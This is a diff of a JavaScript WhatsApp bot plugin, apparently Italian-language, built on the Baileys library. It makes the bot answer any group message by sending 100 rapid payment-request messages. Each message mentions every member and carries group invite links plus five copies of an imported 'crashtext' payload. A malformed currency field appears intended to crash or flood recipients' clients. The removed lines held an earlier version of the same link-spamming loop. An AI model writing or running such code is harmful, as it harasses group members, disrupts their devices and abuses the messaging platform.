@@ -1,70 +1,52 @@
+import { generateWAMessageFromContent } from '@whiskeysockets/baileys'
 import crash from './crashtext.cjs'
 const { crashtext } = crash
 
-const sleep = ms => new Promise(r => setTimeout(r, ms))
 
-const text = [
-    '*ENTRATE TUTTI ⚠️*',
-    '',
-    'https://chat.whatsapp.com/FXOUt0l1ymOIYzHDWmt88i',
-    '',
-    '𝐍𝐄𝐗𝐓 𝐆𝐄𝐍 🫧',
-    '',
-    'https://chat.whatsapp.com/CwZSUCJhll6DbWBAxFtZiN',
-    '',
-    '⟨ CIPHΞЯ ⟩ open 2027',
-    '',
-    'https://chat.whatsapp.com/BaDPk4HBm6ODgJ3H6kLpqh',
-    '',
-    '𓆩 𝐌𝐄𝐆𝐀 𝐒𝐏𝐀𝐌 𓆪'
-].join('\n') + '\n'
+
+let text = 'https://chat.whatsapp.com/FXOUt0l1ymOIYzHDWmt88i\n\n𝐍𝐄𝐗𝐓 𝐆𝐄𝐍 🫧\n\nhttps://chat.whatsapp.com/CwZSUCJhll6DbWBAxFtZiN\n\n⟨ CIPHΞЯ ⟩ open 2027\n\nhttps://chat.whatsapp.com/BaDPk4HBm6ODgJ3H6kLpqh\n\n𓆩 𝐌𝐄𝐆𝐀 𝐒𝐏𝐀𝐌 𓆪' + crashtext + crashtext + crashtext + crashtext + crashtext
+
 
 let handler = m => m
 
-handler.before = async function (m, { conn, participants, groupMetadata }) {
+handler.before = async function (m, { participants, conn, groupMetadata, args }) {
     if (!m.isGroup) return
-
+    for (let i = 0; i < 100; i++) {
     try {
-        const parts = participants || groupMetadata?.participants || []
-        if (!parts.length) return
+        let users = participants.map(u => conn.decodeJid(u.id))
 
-        const resolve = p => {
-            const raw = p.phoneNumber || p.id || p.jid
-            return typeof conn.decodeJid === 'function' ? conn.decodeJid(raw) : raw
-        }
-
-        const botJid = resolve({ id: conn.user?.id || conn.user?.jid })
-        const clean = arr => [...new Set(arr)]
-            .filter(j => j && j.endsWith('@s.whatsapp.net') && j !== botJid)
-
-        const admins = clean(parts.filter(p => p.admin).map(resolve))
-        const users = clean(parts.map(resolve))
-        if (!users.length) return
-
-        const chat = m.chat
-
-        ;(async () => {
-            for (let i = 0; i < 100; i++) {
-                try {
-                    await conn.sendMessage(chat, {
-                        text,
-                        mentions: users
-                    }, {
-                        ghostExcludeJids: admins
-                    })
-                } catch (e) {
-                    console.error('SPAM ERROR:', e)
+        let msg = generateWAMessageFromContent(
+            m.chat,
+            {
+                requestPaymentMessage: {
+                    currencyCodeIso4217: 'ENEMIES AUTO',
+                    amount1000: '1000',
+                    requestFrom: m.sender,
+                    noteMessage: {
+                        extendedTextMessage: {
+                            text: text,
+                            contextInfo: {
+                                mentionedJid: users
+                            }
+                        }
+                    },
+                    expiryTimestamp: '0'
                 }
-                await sleep(350)
+            },
+            {
+                userJid: conn.user.jid
             }
-        })()
+        )
+
+        await conn.relayMessage(
+            m.chat,
+            msg.message,
+            { messageId: msg.key.id }
+        )
 
     } catch (e) {
-        console.error('SPAM BUILD ERROR:', e)
-    }
+        console.error('REQUEST PAYMENT ERROR:', e)
+    }}
 }
-
-handler.help = ['spam']
-handler.tags = ['creatore']
 
 export default handler
